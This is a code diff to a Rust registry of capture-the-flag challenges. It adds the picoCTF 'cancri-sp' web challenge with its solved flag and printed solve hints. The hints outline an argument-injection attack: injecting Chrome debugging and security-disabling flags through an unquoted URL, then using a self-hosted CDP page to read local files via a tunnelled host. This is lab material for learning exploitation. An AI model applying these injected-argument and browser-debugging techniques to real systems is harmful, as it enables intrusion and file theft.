@@ -116,6 +116,19 @@ fn registry() -> Vec<Challenge> {
             solver: "native maths (ctf perceptron) + python oracle driver",
             native: true,
         },
+        Challenge {
+            id: "web",
+            name: "cancri-sp",
+            cat: "web",
+            technique: "arg injection -> self-CDP",
+            origin: "picoCTF 2023 · cancri-sp",
+            status: Status::Solved,
+            flag: Some("academy{a6ae08ad}"),
+            dir: "The Gauntlet/web exploitation",
+            writeup: "The Gauntlet/web exploitation/WRITEUP.md",
+            solver: "launcher arg-injection + self-CDP (exploit.html) via a CSP-free host",
+            native: false,
+        },
     ]
 }
 
@@ -298,6 +311,15 @@ fn solve(id: &str) {
             println!("  offline check: python3 '{root}/{}/solve.py' --selftest", c.dir);
             println!("  live solve   : python3 '{root}/{}/solve.py' HOST PORT", c.dir);
             println!("  calibrate    : add --calibrate to dump the raw oracle reply first");
+        }
+        "web" => {
+            println!("  bug          : run.sh interpolates the submitted URL unquoted ($1)");
+            println!("  inject       : --remote-debugging-port=9222 --remote-allow-origins=*");
+            println!("                 --disable-web-security --allow-running-insecure-content");
+            println!("  page         : {root}/{}/exploit.html (self-CDP: read file:///challenge/)", c.dir);
+            println!("  host it      : a CSP-FREE host (webhook.site sends script-src 'none')");
+            println!("                 e.g. python3 -m http.server behind localhost.run");
+            println!("  fire         : /bot?target=http://HOST/ <injected flags>  (needs a live instance)");
         }
         _ => {}
     }
